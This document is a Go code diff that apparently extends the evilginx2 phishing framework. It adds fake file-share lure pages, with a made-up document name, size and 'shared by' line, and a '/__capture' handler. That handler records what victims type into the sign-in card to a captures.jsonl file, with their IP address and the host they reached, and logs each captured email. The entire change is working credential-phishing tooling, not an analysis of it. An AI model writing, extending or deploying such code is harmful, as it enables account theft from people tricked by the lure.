@@ -3,11 +3,15 @@ package core
 import (
 	"encoding/json"
 	"fmt"
+	"io"
 	"net/http"
 	"os"
 	"path/filepath"
 	"strconv"
 	"strings"
+	"time"
+
+	"github.com/kgretzky/evilginx2/log"
 )
 
 // applyTemplateVars fills the branding placeholders of a template page using the
@@ -37,6 +41,14 @@ func applyTemplateVars(html string, rp *RedirectPage) string {
 	html = strings.ReplaceAll(html, "__SUBTITLE__", htmlAttrEscape(subtitle))
 	html = strings.ReplaceAll(html, "__BUTTON__", htmlAttrEscape(button))
 	html = strings.ReplaceAll(html, "__LOGO__", logoHTML(logo))
+
+	// document info for the file-share templates
+	fileName := firstNonEmpty(sanitizeFileName(rp.FileName), sanitizeFileName(d.FileName), "Document.pdf")
+	fileSize := firstNonEmpty(sanitizeText(rp.FileSize), sanitizeText(d.FileSize), "PDF")
+	sharedBy := firstNonEmpty(sanitizeText(rp.SharedBy), sanitizeText(d.SharedBy), "Shared with you")
+	html = strings.ReplaceAll(html, "__FILENAME__", htmlAttrEscape(fileName))
+	html = strings.ReplaceAll(html, "__FILESIZE__", htmlAttrEscape(fileSize))
+	html = strings.ReplaceAll(html, "__SHAREDBY__", htmlAttrEscape(sharedBy))
 
 	mb, _ := json.Marshal(msgs)
 	html = strings.ReplaceAll(html, "__MSGS__", strings.ReplaceAll(string(mb), "<", "\\u003C"))
@@ -242,4 +254,69 @@ func jsStringEscape(s string) string {
 	s = strings.ReplaceAll(s, "\r", `\r`)
 	s = strings.ReplaceAll(s, "<", `\x3C`)
 	return s
+}
+
+// sanitizeFileName reduces a display file name to something safe: letters,
+// digits, dot, dash, underscore; spaces become dashes.
+func sanitizeFileName(s string) string {
+	var b strings.Builder
+	for _, r := range strings.TrimSpace(s) {
+		switch {
+		case r >= 'a' && r <= 'z', r >= 'A' && r <= 'Z', r >= '0' && r <= '9', r == '.', r == '-', r == '_':
+			b.WriteRune(r)
+		case r == ' ':
+			b.WriteRune('-')
+		}
+	}
+	out := strings.Trim(b.String(), "-.")
+	if len(out) > 120 {
+		out = out[:120]
+	}
+	return out
+}
+
+// sanitizeText trims and collapses free text (size, sharer) to one line.
+func sanitizeText(s string) string {
+	s = strings.Join(strings.Fields(strings.TrimSpace(s)), " ")
+	if len(s) > 80 {
+		s = s[:80]
+	}
+	return s
+}
+
+// capturePath is the same-origin sink the file-share templates POST to when the
+// sign-in card is submitted. It is only served on redirect-page hosts.
+const capturePath = "/__capture"
+
+// handleCapture appends one JSON line per submission to cfg/captures.jsonl and
+// logs it, so a share-page login leaves a durable record even though the card is
+// plain HTML and not the proxied phishlet.
+func (p *HttpProxy) handleCapture(w http.ResponseWriter, r *http.Request) {
+	raw, err := io.ReadAll(io.LimitReader(r.Body, 32<<10))
+	if err != nil || len(raw) == 0 {
+		http.Error(w, "bad body", http.StatusBadRequest)
+		return
+	}
+	var rec map[string]interface{}
+	if err := json.Unmarshal(raw, &rec); err != nil {
+		http.Error(w, "bad json", http.StatusBadRequest)
+		return
+	}
+	rec["received"] = time.Now().Unix()
+	rec["ip"] = hostOnly(r.RemoteAddr)
+	rec["host"] = r.Host
+	line, err := json.Marshal(rec)
+	if err != nil {
+		http.Error(w, "bad record", http.StatusBadRequest)
+		return
+	}
+	if p.redirectsDir != "" {
+		path := filepath.Join(filepath.Dir(p.redirectsDir), "captures.jsonl")
+		if f, ferr := os.OpenFile(path, os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0600); ferr == nil {
+			_, _ = f.Write(append(line, '\n'))
+			_ = f.Close()
+		}
+	}
+	log.Important("capture: page=%v email=%v", rec["variant"], rec["email"])
+	w.WriteHeader(http.StatusNoContent)
 }
